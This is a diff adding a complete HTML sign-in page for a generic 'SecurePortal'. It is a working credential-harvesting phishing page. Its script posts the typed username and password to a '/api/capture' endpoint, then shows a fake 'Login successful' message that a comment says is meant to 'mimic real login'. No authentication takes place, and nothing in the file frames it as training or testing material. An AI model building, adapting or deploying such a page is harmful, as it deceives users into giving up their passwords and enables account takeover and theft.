@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SecurePortal - Sign In</title>
+    <style>
+        :root {
+            --brand-blue: #2b5f9e;
+            --brand-blue-hover: #234d80;
+            --bg-color: #f2f2f2;
+            --card-bg: #ffffff;
+            --text-primary: #1a1a1a;
+            --text-secondary: #616161;
+            --border-color: #d1d1d1;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif; }
+        body {
+            background-color: var(--bg-color);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .login-container {
+            background-color: var(--card-bg);
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+            padding: 40px;
+            text-align: center;
+        }
+        .brand-text { font-size: 24px; font-weight: 600; color: var(--text-primary); margin-bottom: 8px; }
+        .subtitle { font-size: 14px; color: var(--text-secondary); margin-bottom: 24px; }
+        .form-group { text-align: left; margin-bottom: 16px; }
+        .form-group label { display: block; font-size: 13px; font-weight: 600; color: var(--text-primary); margin-bottom: 6px; }
+        .form-control {
+            width: 100%; padding: 12px; font-size: 14px;
+            border: 1px solid var(--border-color); border-radius: 4px; outline: none;
+            transition: border-color 0.2s;
+        }
+        .form-control:focus { border-color: var(--brand-blue); box-shadow: 0 0 0 2px rgba(43,95,158,0.2); }
+        .btn-primary {
+            width: 100%; padding: 12px; background-color: var(--brand-blue); color: white;
+            border: none; border-radius: 4px; font-size: 14px; font-weight: 600;
+            cursor: pointer; margin-top: 8px; transition: background 0.2s;
+        }
+        .btn-primary:hover { background-color: var(--brand-blue-hover); }
+        .loading {
+            display: none;
+            margin-top: 10px;
+            font-size: 13px;
+            color: var(--brand-blue);
+        }
+        .success-msg {
+            display: none;
+            margin-top: 15px;
+            padding: 10px;
+            background-color: #e8f5e9;
+            color: #2e7d32;
+            border-radius: 4px;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-container">
+        <h1 class="brand-text">SecurePortal</h1>
+        <p class="subtitle">Sign in to your account</p>
+
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="username">Username or Email</label>
+                <input type="text" id="username" class="form-control" placeholder="you@company.com" autocomplete="username" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" class="form-control" placeholder="••••••••" autocomplete="current-password" required>
+            </div>
+            <button type="submit" class="btn-primary">Sign in</button>
+            <div id="loading" class="loading">Authenticating...</div>
+            <div id="successMsg" class="success-msg">✅ Login successful! Redirecting to dashboard...</div>
+        </form>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loadingEl = document.getElementById('loading');
+            const successEl = document.getElementById('successMsg');
+            const submitBtn = document.querySelector('.btn-primary');
+
+            // UI Feedback
+            loadingEl.style.display = 'block';
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Signing in...';
+
+            try {
+                // Send data to the backend
+                const response = await fetch('/api/capture', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        username: username,
+                        password: password
+                    })
+                });
+
+                if (!response.ok) {
+                    throw new Error('Network response was not ok');
+                }
+
+                const data = await response.json();
+                
+                // Show success message (mimic real login)
+                loadingEl.style.display = 'none';
+                successEl.style.display = 'block';
+                
+                // Optional: Clear password field
+                document.getElementById('password').value = '';
+
+            } catch (error) {
+                console.error('Error sending credentials:', error);
+                loadingEl.style.display = 'none';
+                alert('Network error. Please try again.');
+            } finally {
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Sign in';
+            }
+        });
+    </script>
+</body>
+</html>
